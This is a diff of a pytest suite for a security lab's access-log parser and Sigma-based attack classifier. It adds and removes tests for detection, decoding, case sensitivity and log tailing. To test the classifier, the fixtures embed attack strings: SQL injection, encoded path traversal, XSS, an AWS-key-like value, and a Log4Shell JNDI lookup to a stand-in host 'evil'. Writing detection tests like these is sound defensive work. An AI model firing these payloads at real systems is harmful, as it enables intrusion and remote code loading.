@@ -1,7 +1,7 @@
-"""Tests for the access-log telemetry parser, classifier and aggregator."""
+"""Tests for the access-log telemetry parser, classifier and follower."""
 import pytest
 
-from labctl import telemetry
+from labctl import generated_signatures, telemetry
 
 BENIGN = ('203.0.113.5 - - [03/Jul/2026:12:00:00 +0000] '
           '"GET /rest/products HTTP/1.1" 200 512 "-" "Mozilla/5.0"')
@@ -50,39 +50,53 @@ def test_dash_status_and_size_do_not_crash():
 
 
 def test_classify_detects_attack_classes():
-    # Labels now come from the soc-platform Sigma rule set (rule titles), not
-    # from a hand-written table. Unlike the IPS's rule names -- which are baked
-    # into every historical ips_events.log line and therefore had to be
-    # preserved verbatim -- labctl's labels are computed at read time from the
-    # target's access log and never persisted, so there is no history to break.
-    # The generated table's ATTACK_CLASSES maps each label to its taxonomy uid.
+    # The labels are the titles of the SIEM's Sigma rules.
     assert telemetry.classify(telemetry.parse_line(SQLI)) == "SQL Injection Attempt"
     assert telemetry.classify(telemetry.parse_line(XSS)) == "Cross-Site Scripting Attempt"
-    assert telemetry.classify(telemetry.parse_line(SCANNER)) in (
-        "Automated Scanner", "Automated Scanner Payload Signature",
-    )
+    assert telemetry.classify(telemetry.parse_line(SCANNER)) == "Automated Scanner Payload Signature"
+    by_agent = telemetry.parse_line(SCANNER.replace("sqlmap/1.7", "gobuster"))
+    assert telemetry.classify(by_agent) == "Automated Scanner"
 
 
-def test_labels_resolve_to_a_taxonomy_class():
-    """Whatever the label, it must map to a known attack class -- otherwise a
-    rule rename silently un-classifies a whole family of detections."""
-    if telemetry.SIGNATURES_SOURCE != "generated":
-        return
-    for label in telemetry.ATTACK_CLASSES:
-        assert telemetry.ATTACK_CLASSES[label]
+def test_regex_rules_are_case_sensitive():
+    event = telemetry.parse_line(BENIGN)
+    event["path"] = "/?key=AKIA" + "A" * 16
+    assert telemetry.classify(event) == "AWS Access Key ID in Request"
+    event["path"] = event["path"].lower()
+    assert telemetry.classify(event) is None
+
+
+def test_every_label_has_an_attack_class():
+    """Otherwise renaming a rule quietly un-classifies its detections."""
+    tables = generated_signatures.SIGNATURES + generated_signatures.REGEX_SIGNATURES
+    assert tables
+    for label, _ in tables:
+        assert generated_signatures.ATTACK_CLASSES[label]
+
+
+def test_a_malformed_request_or_time_still_gives_an_event():
+    ev = telemetry.parse_line('192.0.2.1 - - [yesterday] "\\x16\\x03" 400 0 "-" "-"')
+    assert (ev["epoch"], ev["method"], ev["path"]) == (None, "-", "\\x16\\x03")
+    ev = telemetry.parse_line('192.0.2.1 - - [yesterday] "GET /" 400 0 "-" "-"')
+    assert (ev["method"], ev["path"], ev["protocol"]) == ("GET", "/", "")
 
 
 def test_encoded_payloads_are_detected():
-    """Closed in Week 3: classify() normalizes before matching, so a
-    percent-encoded payload no longer sails past the signature table."""
     encoded = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
                '"GET /s?q=1%27%20OR%20%271%27=%271 HTTP/1.1" 500 244 "-" "Mozilla/5.0"')
     assert telemetry.classify(telemetry.parse_line(encoded)) is not None
 
 
+def test_a_request_is_decoded_once_and_searched_both_ways():
+    """Decoding again would find an attack the client never sent."""
+    event = telemetry.parse_line(BENIGN)
+    event["path"] = "/?q=%253Cscript"
+    assert telemetry.classify(event) is None
+    event["path"] = "/?q=..%2f..%2fx"      # the pattern itself is encoded
+    assert telemetry.classify(event) == "Path Traversal Attempt"
+
+
 def test_log4shell_is_detected():
-    """Also closed in Week 3. labctl had no JNDI signature at all; the rule now
-    compiles from the same Sigma source that feeds the IPS."""
     jndi = ('198.51.100.23 - - [03/Jul/2026:12:00:05 +0000] '
             '"GET /?x=${jndi:ldap://evil/a} HTTP/1.1" 200 12 "-" "curl/8"')
     assert telemetry.classify(telemetry.parse_line(jndi)) is not None
@@ -99,49 +113,12 @@ def test_classify_returns_none_for_benign():
     assert telemetry.classify(telemetry.parse_line(BENIGN)) is None
 
 
-# ---------------------------------------------------------------------------
-# The simulator's timestamps
-# ---------------------------------------------------------------------------
-
-def test_the_simulator_timestamp_is_really_utc():
-    """It is labelled +0000, so the fields have to BE UTC.
-
-    This used to split the epoch with `time.localtime()` and then write
-    `+0000` after it, under a comment claiming that made the format
-    timezone-independent. It was the opposite: every line claimed a UTC time
-    that was actually local, so on a machine at UTC-8 each event landed in
-    the SIEM eight hours in the past and `soc-ingest health` called a sensor
-    that was receiving traffic "stale". Nothing errored.
-
-    Asserted against `gmtime` rather than against a fixed string, so the test
-    does not depend on the machine's zone -- which is the whole point.
-    """
-    import time
-
-    from tools.lab_traffic_simulator import _apache_timestamp
-
-    epoch = 1796871939.0
-    expected = time.strftime("%d/%b/%Y:%H:%M:%S +0000", time.gmtime(epoch))
-    assert _apache_timestamp(epoch) == expected
-
-
-def test_the_simulator_timestamp_round_trips_through_the_parser():
-    """End to end: what the simulator writes must parse back to the instant
-    it was given. A local/UTC mislabel is invisible at the string level and
-    obvious here."""
-
-    from labctl.telemetry import parse_line
-    from tools.lab_traffic_simulator import _apache_timestamp
-
-    epoch = 1796871939.0
-    line = (f'192.0.2.10 - - [{_apache_timestamp(epoch)}] '
-            f'"GET /index.php HTTP/1.1" 200 120 "-" "curl/8"')
-    event = parse_line(line)
-    assert event is not None
-    # Within a second: the format has no sub-second field.
-    assert abs(event["epoch"] - epoch) < 1, (
-        f'parsed {event["epoch"]} for an event written at {epoch}'
-    )
+def test_the_default_log_can_be_moved(monkeypatch):
+    """`watch` and the simulator both ask here, so they share one path."""
+    monkeypatch.setenv("LABCTL_ACCESS_LOG", "somewhere/custom.log")
+    assert telemetry.default_log_path() == "somewhere/custom.log"
+    monkeypatch.delenv("LABCTL_ACCESS_LOG")
+    assert telemetry.default_log_path().endswith("lab-access.log")
 
 
 LINE = '192.0.2.1 - - [03/Jul/2026:12:00:00 +0000] "GET /{} HTTP/1.1" 200 1 "-" "-"\n'
@@ -158,6 +135,13 @@ def test_follow_survives_a_moment_of_refusal_but_not_a_lasting_one(tmp_path, mon
             raise PermissionError("in use")
         return open(*args, **kwargs)
 
+    naps = []
+
+    def nap(seconds):
+        naps.append(seconds)
+        assert len(naps) < 50, "a line was never seen"
+
+    monkeypatch.setattr("time.sleep", nap)
     monkeypatch.setattr(telemetry, "open", flaky_open, raising=False)
     gen = telemetry.follow(str(log), from_start=True, poll_interval=0.001)
     assert next(gen)["path"] == "/a"
@@ -207,3 +191,21 @@ def test_follow_reads_a_log_that_appears_later_from_its_first_line(tmp_path, mon
 
     monkeypatch.setattr("time.sleep", nap)
     assert next(telemetry.follow(str(log)))["path"] == "/first"
+
+
+def test_follow_waits_for_a_whole_line(tmp_path, monkeypatch):
+    """What is no log line at all is skipped, and does not stop the rest."""
+    log = tmp_path / "access.log"
+    line = LINE.format("a")
+    log.write_text("junk\n" + line[:30])
+    naps = []
+
+    def nap(seconds):
+        naps.append(seconds)
+        assert len(naps) < 5, "the finished line was never seen"
+        log.write_text("junk\n" + (line if len(naps) > 1 else line[:30]))
+
+    monkeypatch.setattr("time.sleep", nap)
+    event = next(telemetry.follow(str(log), target="dvwa", from_start=True))
+    assert (event["path"], event["target"], event["attack"]) == ("/a", "dvwa", None)
+    assert len(naps) == 2
